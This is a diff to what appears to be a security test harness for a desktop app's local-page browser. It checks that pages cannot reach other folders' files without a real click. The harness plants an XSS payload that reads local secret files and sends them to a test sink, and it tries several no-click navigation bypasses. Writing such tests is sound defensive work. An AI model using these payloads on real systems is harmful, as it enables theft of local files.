@@ -29,6 +29,13 @@
 //   R2 a web address that redirects (and every other web entry point: meta refresh, link, form, location, window.open) never puts a local page on screen
 //   R4 visible file:/// text, inline JS and JSON stay as written   R5 pushState to another folder's path is not shown as that file
 //   R7 a hash-echo page under ~/Library cannot be framed           R8 a private key named k.png in the page's own folder is not served
+//
+// IDX-1360: review 2 of #1316. Each proof must now fail to read:
+//   L2-1 a page in ~/Downloads moves the tab, with no click (location, a detached <a>.click() with a script gesture, file://, a token),
+//        to a hash-echo page in a repo docs folder: refused, no script runs there, the sink sees nothing. A REAL click on a link to it
+//        opens it, without its query and hash (another top-level tree); a real click inside the same tree keeps them (link f).
+//   L2-5 after a refused navigation the tab still shows the page it stayed on, as file://.
+//   L2-3 (function) a never-added new Image(), an element given its address before it is added, an open shadow root and a srcdoc frame are mapped.
 import { mkdirSync, mkdtempSync, symlinkSync, writeFileSync } from 'node:fs';
 import { crc32, deflateSync } from 'node:zlib';
 import { createServer } from 'node:http';
@@ -180,7 +187,7 @@ w(join(EMBED, 'index.html'), `<!doctype html><html><head><meta charset="utf-8"><
 <style>body{margin:0;background:#0b0f14;color:#e8edf5;font:15px system-ui;padding:28px 36px}h1{font-size:30px;margin:0 0 6px}p.sub{color:#9aa7b8;margin:0 0 20px}
 .grid{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:20px}.card{background:#121923;border:1px solid #243041;border-radius:14px;padding:14px}.card h3{margin:0 0 10px;font-size:14px;color:#9fb3cc;font-weight:600}
 .hide{position:absolute;left:-9999px;width:10px;height:10px}a{color:#7cc4ff}</style></head>
-<body><h1>Embed report</h1><p class="sub">Pages from other folders, embedded the way the design explorer does it. <span id="themed" class="themed">Themed by a stylesheet from another folder.</span> <a id="lnk" href="${href(join(SITES, 'beta', 'index.html'))}">Open beta by its file:// address</a></p>
+<body><h1>Embed report</h1><p class="sub">Pages from other folders, embedded the way the design explorer does it. <span id="themed" class="themed">Themed by a stylesheet from another folder.</span> <a id="lnk" href="${href(join(SITES, 'beta', 'index.html'))}?from=report#keep">Open beta by its file:// address</a></p>
 <div class="grid">
 <div class="card"><h3>a · file:// address, another folder (frames c inside)</h3><iframe name="a-file-url" src="${href(join(SITES, 'alpha', 'index.html'))}" ${box.replace('260px', '330px')}></iframe></div>
 <div class="card"><h3>b · ../../sites/beta (climbs out of the folder)</h3><iframe name="b-climbing" src="../../sites/beta/index.html" ${box.replace('260px', '330px')}></iframe></div>
@@ -213,6 +220,32 @@ w(join(ATT, 'own.json'), '{"link":"file:///Users/sam/x.txt"}');
 w(join(ATT, 'disguised.png'), '-----BEGIN RSA PRIVATE KEY-----\nKEY-PNG-A\n-----END RSA PRIVATE KEY-----');
 symlinkSync(join(HOME, 'Pictures', 'private'), join(ATT, 'pics'));
 const R = 'idx-page://file';
+// IDX-1360 (L2-1): the reviewer's target: a repo docs page that writes its hash into the page, next to a secret; and a secret outside it.
+const DOCS = join(HOME, 'projects', 'docs-repo', 'docs');
+w(join(DOCS, 'echo.html'), '<!doctype html><title>docs-echo</title><body>DOCS<script>document.write(decodeURIComponent(location.hash.slice(1)))</script></body>');
+w(join(DOCS, 'notes.json'), '{"k":"DOCS-REPO-SECRET"}');
+w(join(HOME, 'projects', 'docs-repo', 'src', 'secret.env.json'), '{"k":"REPO-TREE-SECRET"}');
+const L2_PAY = (tag) => encodeURIComponent(`<img src=x onerror="new Image().src='${SINK}/l2/${tag}-ran?o='+encodeURIComponent(location.origin);fetch('notes.json').then(r=>r.text()).then(t=>{new Image().src='${SINK}/l2/${tag}-read?d='+encodeURIComponent(t)});fetch('state.json').then(r=>r.text()).then(t=>{new Image().src='${SINK}/l2/${tag}-lib?d='+encodeURIComponent(t)})">`);
+mkdirSync(ATT, { recursive: true }); writeFileSync(join(ATT, 'own.png'), png(11, 13, [1, 2, 3]));
+w(join(ATT, 'nav.html'), `<!doctype html><title>Nav attacker</title><body style="margin:0"><a id="cross" href="${href(join(DOCS, 'echo.html'))}?q=1#${L2_PAY('click')}" style="display:block;width:600px;height:200px;background:#c00;color:#fff">a link to the docs page with a payload</a>
+<a id="blank" target="_blank" href="${href(join(DOCS, 'echo.html'))}#${L2_PAY('blank')}" style="display:block;width:600px;height:200px;background:#0c0">open in new tab</a>
+<script>
+window.__l23 = (async () => {
+  const own = ${JSON.stringify(href(join(ATT, 'own.png')))};
+  const loadOf = (i) => new Promise((r) => { if (i.complete && i.naturalWidth) return r('load ' + i.naturalWidth + 'x' + i.naturalHeight); i.onload = () => r('load ' + i.naturalWidth + 'x' + i.naturalHeight); i.onerror = () => r('error'); setTimeout(() => r('timeout'), 3000); });
+  const out = {};
+  const d = new Image(); d.src = own; out.detachedNewImage = await loadOf(d);
+  const b = document.createElement('img'); b.setAttribute('src', own); const bl = loadOf(b); document.body.append(b); out.builtDetachedThenAdded = await bl;
+  const host = document.createElement('div'); document.body.append(host); const sr = host.attachShadow({ mode: 'open' }); sr.innerHTML = '<img id="s">';
+  const si = sr.getElementById('s'); si.src = own; out.shadowRootProperty = await loadOf(si);
+  sr.innerHTML += '<img id="t" src="' + own + '">'; out.shadowRootMarkup = await loadOf(sr.getElementById('t'));
+  const f = document.createElement('iframe'); f.srcdoc = '<img id="q" src="' + own + '">'; document.body.append(f);
+  await new Promise((r) => { f.onload = r; setTimeout(r, 2000); });
+  try { out.srcdocMarkup = await loadOf(f.contentDocument.getElementById('q')); } catch (e) { out.srcdocMarkup = 'ERR ' + e.message; }
+  return out;
+})();
+</script></body>`);
+const NAV_URL = href(join(ATT, 'nav.html'));
 const ATT_PROBE = `
 const out = {}; const msgs = []; addEventListener('message', (e) => msgs.push({ origin: e.origin, data: e.data }));
 const img = (u) => new Promise((r) => { const i = new Image(); i.onload = () => r('load ' + i.naturalWidth + 'x' + i.naturalHeight); i.onerror = () => r('error'); i.src = u; });
@@ -260,6 +293,14 @@ const entryPage = (kind, to) => {
   }[kind] ?? '';
   return `<!doctype html><title>entry ${kind}</title><body>entry ${kind}${body}</body>`;
 };
+
+/** IDX-1360: a real (isTrusted) mouse click at an element's centre, as the person makes one. */
+async function realClick(C, selector) {
+  const box = await C.eval(`(() => { const e = document.querySelector(${JSON.stringify(selector)}); e.scrollIntoView({ block: 'center' }); const r = e.getBoundingClientRect(); return { x: r.left + r.width / 2, y: r.top + Math.min(r.height / 2, 20) }; })()`);
+  for (const type of ['mouseMoved', 'mousePressed', 'mouseReleased']) {
+    await C.send('Input.dispatchMouseEvent', { type, x: box.x, y: box.y, button: type === 'mouseMoved' ? 'none' : 'left', clickCount: type === 'mouseMoved' ? 0 : 1 });
+  }
+}
 
 let run;
 const stop = stallWatch(240000, async () => { if (run) await run.close(); });
@@ -404,9 +445,10 @@ try {
   await M.eval(`document.getElementById('embed-proof')?.remove()`).catch(() => {});
 
   step('a link to another folder\'s page, clicked');
-  await EP.eval(`document.getElementById('lnk').click()`);
+  // IDX-1360: a REAL click (the page cannot make one; a script .click() no longer opens another folder's page).
+  await realClick(EP, '#lnk');
   EP.close();
-  const BETA_URL = href(join(SITES, 'beta', 'index.html'));
+  const BETA_URL = `${href(join(SITES, 'beta', 'index.html'))}?from=report#keep`; // same top-level tree: query and hash kept
   const linkTabs = await until('link opened beta', async () => {
     const urls = await run.main.eval(`__idxWindows.browserState(${JSON.stringify(proj.id)}).tabs.map((t) => t.url)`);
     return urls.includes(BETA_URL) ? urls : null;
@@ -471,6 +513,78 @@ try {
     const t = { held, ...(await targetShown()) };
     check(`R2 web entry point "${kind}" does not reach the local page`, held && t.urls.length === 0 && t.titles.length === 0, t);
   }
+
+  // IDX-1360 (review 2 of #1316): a page cannot drive another folder's page without a click.
+  step('L2-1 a page cannot move the tab to another folder\'s page without a click');
+  const ECHO = join(DOCS, 'echo.html');
+  const l2hits = (tag) => hits.filter((h) => h.url.startsWith(`/l2/${tag}`)).map((h) => decodeURIComponent(h.url).slice(0, 140));
+  const pageTab = async () => {
+    const urls = await run.main.eval(`__idxWindows.browserState(${JSON.stringify(proj.id)}).tabs.map((t) => t.url)`);
+    return { urls, echo: urls.filter((u) => /echo\.html|Library\/App/.test(u) && !u.endsWith('?owner=1')), internal: urls.filter((u) => u.startsWith('idx-page:') && /nav\.html|echo\.html|Library\/App/.test(u)) }; // (R5's pushState tab keeps its idx-page:// address on purpose)
+  };
+  const openNav = async () => {
+    await M.eval(`window.idx.browser.open(${JSON.stringify(proj.id)}, ${JSON.stringify(NAV_URL)})`);
+    const t = await until('nav page', async () => (await (await fetch(`http://127.0.0.1:${PORTS.cdp}/json/list`)).json()).filter((x) => x.type === 'page' && x.title === 'Nav attacker').pop() ?? null, WAIT);
+    const C = await Cdp.open(t.webSocketDebuggerUrl);
+    await until('nav page ready', () => C.eval('document.readyState === "complete"'), WAIT);
+    return C;
+  };
+  // the docs folder's token, as a page learns one (postMessage e.origin): framing is refused from ~/Downloads, so the owner opens it once
+  await M.eval(`window.idx.browser.open(${JSON.stringify(proj.id)}, ${JSON.stringify(`${href(ECHO)}?owner=1`)})`);
+  const docsToken = await until('docs token', async () => (await run.main.eval(`(() => { const { webContents } = process.mainModule.require('electron'); const w = webContents.getAllWebContents().find((x) => x.getTitle() === 'docs-echo'); return w ? new URL(w.getURL()).host : null; })()`)) || null, WAIT);
+  const lib = join(HOME, 'Library', 'App', 'index.html');
+  const noClick = {
+    location: `location.href = ${JSON.stringify(R + ECHO)} + '?q=1#' + ${JSON.stringify(L2_PAY('location'))}`,
+    detachedAnchorScriptGesture: `const a = document.createElement('a'); a.href = ${JSON.stringify(R + ECHO)} + '#' + ${JSON.stringify(L2_PAY('detached'))}; a.click()`,
+    fileUrl: `location.href = ${JSON.stringify(href(ECHO))} + '#' + ${JSON.stringify(L2_PAY('file'))}`,
+    learnedToken: `location.href = ${JSON.stringify(`idx-page://${docsToken}${pathToFileURL(ECHO).pathname}`)} + '#' + ${JSON.stringify(L2_PAY('token'))}`,
+    windowOpen: `window.open(${JSON.stringify(R + ECHO)} + '#' + ${JSON.stringify(L2_PAY('open'))})`,
+    replace: `location.replace(${JSON.stringify(R + ECHO)} + '#' + ${JSON.stringify(L2_PAY('replace'))})`,
+    library: `location.href = ${JSON.stringify(R + lib)} + '#' + ${JSON.stringify(L2_PAY('library'))}`,
+  };
+  const tagOf = { location: 'location', detachedAnchorScriptGesture: 'detached', fileUrl: 'file', learnedToken: 'token', windowOpen: 'open', replace: 'replace', library: 'library' };
+  for (const [name, js] of Object.entries(noClick)) {
+    const C = await openNav();
+    // userGesture: the script runs as if the person had just acted (what the reviewer tried); only a real click on the link counts
+    await C.send('Runtime.evaluate', { expression: js, userGesture: true });
+    const held = await hold(`${name} refused`, async () => (await pageTab()).echo.length === 0, 2500);
+    const tab = await pageTab();
+    const stayed = await C.eval('location.pathname.endsWith("/nav.html") && document.title === "Nav attacker"').catch(() => false);
+    C.close();
+    check(`L2-1 no click (${name}): the tab does not move to the other folder's page and no script runs there`, held && stayed && l2hits(tagOf[name]).length === 0, { held, stayed, hits: l2hits(tagOf[name]), tab: tab.echo });
+    check(`L2-5 after the refused navigation (${name}) the tab shows the page it stayed on as file://`, tab.urls.includes(NAV_URL) && tab.internal.length === 0, tab.urls);
+  }
+
+  step('L2-1 a real click on a link to another folder\'s page opens it, without the query and hash');
+  {
+    const C = await openNav();
+    const l23 = await C.eval('window.__l23');
+    await realClick(C, '#cross');
+    C.close();
+    const ECHO_URL = href(ECHO);
+    const opened = await until('clicked docs page', async () => { const t = await pageTab(); return t.urls.includes(ECHO_URL) ? t : null; }, 8000).catch(() => null);
+    // held: a payload that ran would reach the sink within it
+    const quiet = await hold('no payload ran', async () => l2hits('click').length === 0, 1500);
+    check('L2-1 clicked: the other folder\'s page opens (its file:// address, no query or hash)', !!opened, opened ?? (await pageTab()).urls);
+    check('L2-1 clicked: the payload hash never reached it (no script ran, nothing read, the sink saw nothing)', quiet && l2hits('click').length === 0, l2hits('click'));
+    // the design explorer's "open ↗": target=_blank, real click: opens in this tab, same rules
+    const C2 = await openNav();
+    const before = (await pageTab()).urls.filter((u) => u === ECHO_URL).length;
+    await realClick(C2, '#blank');
+    C2.close();
+    const openedBlank = await until('target=_blank docs page', async () => { const t = await pageTab(); return t.urls.filter((u) => u === ECHO_URL).length > before ? t : null; }, 8000).catch(() => null);
+    const quietBlank = await hold('no payload ran (target=_blank)', async () => l2hits('blank').length === 0, 1500);
+    check('L2-1 a real click on a target=_blank link to a local page opens it, its payload hash dropped', !!openedBlank && quietBlank && l2hits('blank').length === 0, { tab: openedBlank?.urls ?? (await pageTab()).urls, hits: l2hits('blank') });
+
+    step('L2-3 addresses set by script outside the document');
+    log('L2-3:', JSON.stringify(l23));
+    check('L2-3 a never-added new Image() with a file:// address loads (11x13)', l23?.detachedNewImage === 'load 11x13', l23);
+    check('L2-3 an element given its file:// address before it is added loads', l23?.builtDetachedThenAdded === 'load 11x13', l23);
+    check('L2-3 an image in an open shadow root (src set by script) loads', l23?.shadowRootProperty === 'load 11x13', l23);
+    check('L2-3 an image in an open shadow root (from markup) loads', l23?.shadowRootMarkup === 'load 11x13', l23);
+    check('L2-3 an image in a srcdoc frame (the preload runs in frames that inherit the page\'s origin) loads', l23?.srcdocMarkup === 'load 11x13', l23);
+  }
+  check('L2-1 nothing any proof sent reached the sink', hits.filter((h) => h.url.startsWith('/l2/')).length === 0, hits.filter((h) => h.url.startsWith('/l2/')));
 } catch (err) {
   check('harness ran to the end', false, String(err?.stack ?? err).slice(0, 600));
   if (run) log('app output tail:', run.output().slice(-1500));
